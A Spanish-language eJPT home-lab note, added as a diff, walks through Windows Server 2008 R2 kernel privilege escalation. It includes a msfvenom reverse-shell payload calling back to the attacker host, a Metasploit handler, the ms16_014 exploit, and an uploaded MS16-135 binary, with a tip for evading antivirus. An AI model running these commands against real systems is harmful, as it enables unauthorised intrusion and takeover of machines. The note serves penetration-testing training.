@@ -1,0 +1,278 @@
+---
+title: "Escalada de privilegios en el kernel de Windows (Win Kernel Privesc)"
+aliases:
+  - "Win Kernel Privesc"
+  - "Windows Kernel Privilege Escalation"
+course: eJPT
+module: "2. Host & Network Penetration Testing"
+type: lab
+tags:
+  - ine/ejpt/windows
+  - tipo/lab
+lang: es
+---
+
+# 🔬 Escalada de privilegios en el kernel de Windows (Win Kernel Privesc)
+
+← [Inicio](../../../../README.md) / [eJPT](../../../README.md) / [Ataques a sistemas](../../1-system-attack.md) / [Windows Attacks](../windows-attacks.md) / **Win Kernel Privesc**
+
+## Lab 1 (Extra)
+
+> [!example] 🔬 **Home Lab**
+> Se ha preparado una máquina virtual vulnerable de *Windows 2008 R2* conectada a la misma red que la máquina virtual Kali.
+> - Sistema anfitrión: `Kali Linux` — IP `192.168.31.128`
+> - Sistema objetivo: `Windows Server 2008 R2` — IP `192.168.31.131` — `test`:`Exploit12345`
+
+> [!warning] ❗ Precaución en entornos de producción
+> **Atacar el espacio de memoria y las aplicaciones del kernel puede provocar caídas del sistema (*crashes*), pérdida de datos, etc. NO lo utilices en sistemas en producción.**
+
+### Explotación
+
+- Obtén una sesión de `Meterpreter` en el objetivo mediante un *payload* manual.
+- Crea el *payload* en la VM de Kali:
+
+```bash
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.31.128 LPORT=4444 -f exe -o payload.exe
+```
+
+- Inicia un servidor web en la VM de Kali:
+
+```
+python3 -m http.server
+```
+
+- En la VM de Win2008, inicia sesión con el usuario `test`:`Exploit12345`:
+  - Abre el enlace `http://192.168.31.128:8000/` y descarga `payload.exe`
+  - Detén el servidor web en la VM de Kali
+- Configura un *handler* para el *payload* en la VM de Kali:
+
+```bash
+msfconsole -q
+```
+
+```bash
+use exploit/multi/handler 
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST 192.168.31.128
+set LPORT 4444
+run
+```
+
+- En la VM de Win2008, ejecuta el *payload* con el usuario `test`:
+
+![](assets/image-20230315174129546.png)
+
+- Revisa la sesión de `meterpreter` en la VM de Kali:
+
+![Sesión de Meterpreter exitosa](assets/image-20230315163132938.png)
+
+- Envía la sesión a segundo plano (*background*):
+
+```bash
+background
+sessions
+```
+
+![](assets/image-20230315163153834.png)
+
+### Escalada de privilegios local
+
+```bash
+# From the meterpreter session
+sessions 7
+getprivs
+
+    Enabled Process Privileges
+    ==========================
+    Name
+    ----
+    SeChangeNotifyPrivilege
+    SeIncreaseWorkingSetPrivilege
+
+getsystem
+    [-] priv_elevate_getsystem: Operation failed: 691 The following was attempted:
+    [-] Named Pipe Impersonation (In Memory/Admin)
+    [-] Named Pipe Impersonation (Dropper/Admin)
+    [-] Token Duplication (In Memory/Admin)
+    [-] Named Pipe Impersonation (RPCSS variant)
+    [-] Named Pipe Impersonation (PrintSpooler variant)
+    [-] Named Pipe Impersonation (EFSRPC variant - AKA EfsPotato)
+# failed
+```
+
+- Enumera vulnerabilidades del kernel de Windows con Metasploit:
+
+```bash
+background
+search suggester
+use post/multi/recon/local_exploit_suggester
+sessions
+set SESSION 7
+run
+```
+
+![Metasploit local_exploit_suggester](assets/image-20230315163350829.png)
+
+```bash
+# Exploitable vulnerabilities modules
+exploit/windows/local/bypassuac_dotnet_profiler
+exploit/windows/local/bypassuac_eventvwr
+exploit/windows/local/bypassuac_sdclt
+exploit/windows/local/cve_2019_1458_wizardopium
+exploit/windows/local/cve_2020_1054_drawiconex_lpe
+exploit/windows/local/ms10_092_schelevator
+exploit/windows/local/ms14_058_track_popup_menu
+exploit/windows/local/ms15_051_client_copy_image
+exploit/windows/local/ms16_014_wmi_recv_notif
+```
+
+- Por ejemplo: [Windows WMI Receive Notification Exploit - ms16_014_wmi_recv_notif](https://www.rapid7.com/db/modules/exploit/windows/local/ms16_014_wmi_recv_notif/)
+  - *Este módulo explota una variable de pila (stack variable) no inicializada en el subsistema WMI de `ntoskrnl`.*
+
+```bash
+use exploit/windows/local/ms16_014_wmi_recv_notif
+set SESSION 7
+set LPORT 4422
+exploit
+```
+
+![Metasploit ms16_014_wmi_recv_notif](assets/image-20230315163942198.png)
+
+![Sesión de Meterpreter con privilegios elevados](assets/image-20230315164013534.png)
+
+- Al utilizar un *exploit* de kernel específico para esta versión del sistema operativo Windows, el atacante puede obtener una sesión de `meterpreter` con **privilegios elevados**.
+
+```bash
+background
+sessions
+```
+
+![Sesiones actuales](assets/image-20230315164442277.png)
+
+### Escalada de privilegios manual
+
+```bash
+sessions 7
+shell
+
+systeminfo
+```
+
+```bash
+systeminfo
+
+Host Name:                 WINSRV2008
+OS Name:                   Microsoft Windows Server 2008 R2 Standard 
+OS Version:                6.1.7601 Service Pack 1 Build 7601
+OS Manufacturer:           Microsoft Corporation
+OS Configuration:          Standalone Server
+OS Build Type:             Multiprocessor Free
+Registered Owner:          Windows User
+Registered Organization:   
+Product ID:                00477-001-0000421-84620
+Original Install Date:     14/03/2023, 17:23:02
+System Boot Time:          15/03/2023, 15:31:32
+System Manufacturer:       VMware, Inc.
+System Model:              VMware Virtual Platform
+System Type:               x64-based PC
+Processor(s):              1 Processor(s) Installed.
+                           [01]: Intel64 Family 6 Model 158 Stepping 9 GenuineIntel ~4200 Mhz
+BIOS Version:              Phoenix Technologies LTD 6.00, 12/11/2020
+Windows Directory:         C:\Windows
+System Directory:          C:\Windows\system32
+Boot Device:               \Device\HarddiskVolume1
+System Locale:             it;Italian (Italy)
+Input Locale:              it;Italian (Italy)
+Time Zone:                 (UTC+01:00) Amsterdam, Berlin, Bern, Rome, Stockholm, Vienna
+Total Physical Memory:     2.047 MB
+Available Physical Memory: 1.391 MB
+Virtual Memory: Max Size:  4.095 MB
+Virtual Memory: Available: 3.399 MB
+Virtual Memory: In Use:    696 MB
+Page File Location(s):     C:\pagefile.sys
+Domain:                    WORKGROUP
+Logon Server:              \\WINSRV2008
+Hotfix(s):                 3 Hotfix(s) Installed.
+                           [01]: KB2999226
+                           [02]: KB3033929
+                           [03]: KB976902
+Network Card(s):           1 NIC(s) Installed.
+                           [01]: Intel(R) PRO/1000 MT Network Connection
+                                 Connection Name: Local Area Connection
+                                 DHCP Enabled:    No
+                                 IP address(es)
+                                 [01]: 192.168.31.131
+                                 [02]: fe80::9934:6f8a:fd0c:bba4
+```
+
+- Guarda la salida de `systeminfo` en un archivo llamado `win2008r2-systeminfo.txt`.
+
+#### Windows-Exploit-Suggester
+
+- Abre una sesión de terminal en la VM de Kali y utiliza [Windows-Exploit-Suggester](https://github.com/AonCyberLabs/Windows-Exploit-Suggester):
+
+```bash
+mkdir Windows-Exploit-Suggester
+cd Windows-Exploit-Suggester
+wget https://raw.githubusercontent.com/AonCyberLabs/Windows-Exploit-Suggester/f34dcc186697ac58c54ebe1d32c7695e040d0ecb/windows-exploit-suggester.py
+# ^^ This is a python3 version of the script
+
+cd Windows-Exploit-Suggester
+python ./windows-exploit-suggester.py --update
+    [*] initiating winsploit version 3.3...
+    [+] writing to file 2023-03-15-mssb.xls
+    [*] done
+pip install xlrd --upgrade
+```
+
+- Usa [https://cloudconvert.com/xlsx-to-xls](https://cloudconvert.com/xlsx-to-xls) para convertir el archivo `2023-03-15-mssb.xls` a `.xlsx` y de vuelta a `.xls`.
+- Ejecuta el script:
+
+```bash
+./windows-exploit-suggester.py --database 2023-03-15-mssb.xls --systeminfo win2008r2-systeminfo.txt
+```
+
+![Windows-Exploit-Suggester](assets/image-20230315171047475.png)
+
+![Windows-Exploit-Suggester](assets/image-20230315171142102.png)
+
+#### MS16-135
+
+- [Microsoft Windows Kernel - 'win32k' Denial of Service (MS16-135)](https://www.exploit-db.com/exploits/40745)
+- [Microsoft Windows Kernel - 'win32k.sys NtSetWindowLongPtr' Local Privilege Escalation (MS16-135) (2)](https://www.exploit-db.com/exploits/41015/)
+
+```bash
+[E]MS16-135: Security Update for Windows Kernel-Mode Drivers (3199135) - Important
+[*]  https://www.exploit-db.com/exploits/40745/ -- Microsoft Windows Kernel - win32k Denial of Service (MS16-135)
+[*]  https://www.exploit-db.com/exploits/41015/ -- Microsoft Windows Kernel - 'win32k.sys' 'NtSetWindowLongPtr' Privilege Escalation (MS16-135) (2)
+[*]  https://github.com/tinysec/public/tree/master/CVE-2016-7255
+```
+
+- Busca **`MS16-135`** en el repositorio de GitHub **[windows-kernel-exploits](https://github.com/SecWiki/windows-kernel-exploits)**:
+  - [Exploit MS16-135](https://github.com/SecWiki/windows-kernel-exploits/tree/master/MS16-135)
+  - Revisa el archivo `C` [41015.c](https://github.com/SecWiki/windows-kernel-exploits/blob/master/MS16-135/41015.c) para verificar si el código hace lo que se espera
+  - En este caso se utilizará el ejecutable precompilado `41015.exe`
+
+- Sabiendo que esta versión específica de Windows es vulnerable a este *exploit*, procede con la explotación.
+
+Usa la sesión de `meterpreter` para subir el archivo `41015.exe` al directorio `temp` dentro del sistema operativo Windows:
+
+```bash
+cd C:\\
+mkdir temp
+cd temp\\
+# Reduce the likelihood of antivirus detection by using the temp directory
+
+upload 41015.exe
+shell
+.\41015.exe 7
+```
+
+![Escalada de privilegios con 41015.exe](assets/image-20230315173113966.png)
+
+> [!note] 🧪 Prueba de detección por antivirus
+> Al intentar copiar el archivo del *exploit* a un *host* Windows protegido, el antivirus lo detectará, por lo que conviene prestar atención.
+>
+> [Análisis en VirusTotal](https://www.virustotal.com/gui/file/5ec6a6c9a7233a7ff68d989d830a2249e94a2784e69d5c8a593d3345da14a6b5)
+>
+> ![](assets/image-20230315173432723.png)
